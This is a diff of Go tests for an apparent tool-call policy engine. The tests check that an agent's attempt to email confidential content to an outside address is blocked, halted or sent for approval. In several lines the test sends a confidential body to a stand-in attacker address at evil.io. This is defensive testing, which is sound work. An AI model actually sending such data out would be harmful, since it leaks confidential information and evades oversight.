@@ -36,8 +36,8 @@ func TestRunKeepsItsBundleAfterActivation(t *testing.T) {
 		t.Fatalf("second call: %+v loads=%d (engine must be cached)", out, loader.calls)
 	}
 	body := e.val("x", "text", confExec)
-	wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CONFIDENTIALITY_EXCEEDS_READERS")
-	wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CONFIDENTIALITY_EXCEEDS_READERS")
+	wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CAPABILITY_CONSTRAINT")
+	wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CAPABILITY_CONSTRAINT")
 	if st := e.q(`SELECT status::text||'/'||denials_count FROM runs WHERE id=$1`, e.run); st != "halted/2" {
 		t.Fatalf("limit must come from the run's own bundle (2), got %s", st)
 	}
@@ -119,7 +119,9 @@ func TestRecipientsNeverSilentlySkipped(t *testing.T) {
 	}
 	// Plus-addressing matches no principal, so a restricted body is not covered for it.
 	body := e.val("notes", "text", internalAlice)
-	wantBlocked(t, e.call("send_email", mailArgs(lit("alice+x@acme.test"), ref(body))), "CONFIDENTIALITY_EXCEEDS_READERS")
+	if out := e.call("send_email", mailArgs(lit("alice+x@acme.test"), ref(body))); out.Status != StatusPendingApproval {
+		t.Fatalf("an uncovered recipient needs approval: %+v", out)
+	}
 	if out := e.call("send_email", mailArgs(lit("Alice@ACME.test"), ref(body))); out.Status != StatusAllowed {
 		t.Fatalf("uppercase alias of a covered principal: %+v", out)
 	}
